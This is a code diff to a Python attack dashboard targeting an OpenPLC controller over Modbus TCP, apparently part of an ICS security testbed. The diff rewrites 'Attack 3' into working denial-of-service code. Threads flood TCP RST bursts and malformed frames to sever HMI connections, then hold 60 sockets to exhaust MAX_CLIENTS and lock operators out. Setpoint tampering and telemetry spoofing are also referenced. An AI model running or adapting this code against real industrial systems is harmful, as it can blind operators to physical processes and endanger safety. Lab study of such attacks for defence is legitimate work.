@@ -28,7 +28,7 @@ HR_CMD_MODE = 1030        # Operating Mode (1 = Auto, 2 = Manual)
 attack_flags = {
     "1": False,  # Attack 1: Setpoint Tampering (T0836)
     "2": False,  # Attack 2: Telemetry Spoofing (T0856)
-    "3": False   # Attack 3: Socket Starvation DoS (T0814)
+    "3": False   # Attack 3: HMI Connection Teardown and Lockout (T0814)
 }
 
 attack_status_msg = {
@@ -138,15 +138,42 @@ def attack_2(spoof_psi=120.0, num_workers=4):
     with state_lock:
         attack_status_msg["2"] = "Stopped"
 
-def _attack_3_socket_starvation_worker(worker_id):
-    """Sub-worker thread for Attack 3 to exhaust sockets and flood queries continuously."""
-    
-    RAW_KEEPALIVE_FRAME = b"\x00\x01\x00\x00\x00\x06\x01\x03\x00\x00\x00\x0a"
-    client_sock = None
+def _rst_burst_worker():
+    """
+    Sub-worker thread that issues rapid TCP RST packets using SO_LINGER to tear down 
+    pre-existing ESTABLISHED sockets on the PLC and force client disconnections.
+    """
     while True:
         with state_lock:
-            if not attack_flags["3"]:
+            if not (attack_flags["3"]):
                 break
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(1.0)
+            s.connect((PLC_HOST, PLC_PORT))
+            # Enable SO_LINGER with 0 timeout -> sends hard TCP RST upon close()
+            s.setsockopt(socket.SOL_SOCKET, socket.SO_LINGER, struct.pack('ii', 1, 0))
+            # Send garbage / malformed MBAP frame to trigger immediate server-side socket error
+            s.sendall(b"\xff\xff\x00\x00\x00\x06\x01\x03\x00\x00\x00\x01")
+            s.close()
+        except Exception:
+            pass
+        time.sleep(0.02)
+
+
+def _starvation_hold_worker(worker_id):
+    """
+    Sub-worker thread that opens and holds persistent TCP sockets with keep-alive 
+    frames to exhaust OpenPLC's MAX_CLIENTS pool, preventing reconnection.
+    """
+    RAW_KEEPALIVE_FRAME = b"\x00\x01\x00\x00\x00\x06\x01\x03\x00\x00\x00\x01"
+    client_sock = None
+    
+    while True:
+        with state_lock:
+            if not (attack_flags["3"]):
+                break
+        
         try:
             if client_sock is None:
                 client_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
@@ -164,35 +191,46 @@ def _attack_3_socket_starvation_worker(worker_id):
                     pass
             client_sock = None
             time.sleep(0.2)
+            
     if client_sock:
-            try:
-                client_sock.close()
-            except Exception:
-                pass
-def attack_3(num_workers=45):
+        try:
+            client_sock.close()
+        except Exception:
+            pass
+def attack_3(num_rst_workers=10, num_hold_workers=60):
     """
-    Exhausts OpenPLC's maximum client connection pool (MAX_CLIENTS)
-    by holding open persistent sockets without releasing them.
+    Attack 3: Active Connection Teardown & Reconnection Lockout (T0814 / T0855).
+    Stage 1: Sends TCP RST packet bursts (SO_LINGER) & malformed frames to sever existing HMI connections.
+    Stage 2: Holds 60+ persistent TCP sockets open to saturate OpenPLC MAX_CLIENTS, preventing reconnection.
     """
-    logging.info(f"[ATTACK-3 STARTED] Modbus TCP Socket Starvation ({num_workers} persistent held sockets)")
-        
+    logging.info(f"[ATTACK-DISRUPTION STARTED] Active Connection Teardown ({num_rst_workers} RST threads) & Lockout ({num_hold_workers} hold threads)")
+    
     workers = []
-    for wid in range(num_workers):
-        t = threading.Thread(target=_attack_3_socket_starvation_worker, args=(wid,), daemon=True)
+    
+    # Launch RST Disruptor Threads
+    for _ in range(num_rst_workers):
+        t = threading.Thread(target=_rst_burst_worker, daemon=True)
+        t.start()
+        workers.append(t)
+        
+    # Launch Socket Lockout Threads
+    for wid in range(num_hold_workers):
+        t = threading.Thread(target=_starvation_hold_worker, args=(wid,), daemon=True)
         t.start()
         workers.append(t)
 
     while True:
         with state_lock:
-            if not attack_flags["3"]:
+            if not (attack_flags["3"]):
                 break
-            attack_status_msg["3"] = f"ACTIVE (Socket Starvation DoS) - Exhausting OpenPLC port {PLC_PORT} with {num_workers} persistent sockets"
+            msg = f"ACTIVE (Teardown & Lockout) - Severed HMI link & holding {num_hold_workers} slots on port {PLC_PORT}"
+            attack_status_msg["3"] = msg
         time.sleep(0.5)
 
     for t in workers:
         t.join(timeout=1.0)
         
-    logging.info("[ATTACK-3 TERMINATED]")
+    logging.info("[ATTACK-DISRUPTION TERMINATED]")
     with state_lock:
         attack_status_msg["3"] = "Stopped"
 
@@ -306,12 +344,12 @@ HTML_TEMPLATE = """
         <!-- Attack 3 Card -->
         <div class="card {% if flags['3'] %}active{% endif %}">
             <div class="card-header">
-                <h3>Attack 3: Modbus Traffic Flooding (MITRE T0814)</h3>
+                <h3>Attack 3: HMI Connection Lockout (MITRE T0814)</h3>
                 <span class="badge {% if flags['3'] %}badge-on{% else %}badge-off{% endif %}">
                     {% if flags['3'] %}RUNNING (RECURSIVE){% else %}INACTIVE{% endif %}
                 </span>
             </div>
-            <p style="margin: 5px 0; color: #cbd5e1; font-size: 14px;">Continuously fires rapid bursts of Modbus queries against port 502 to saturate controller socket threads.</p>
+            <p style="margin: 5px 0; color: #cbd5e1; font-size: 14px;">Continuously Sends rapid RST packet bursts to force-close existing sockets, then holds persistent connections to lockout the HMI.</p>
             <div class="status-text">Status: {{ status['3'] }}</div>
             <div class="btn-group">
                 <form action="/toggle" method="POST" style="flex:1;">
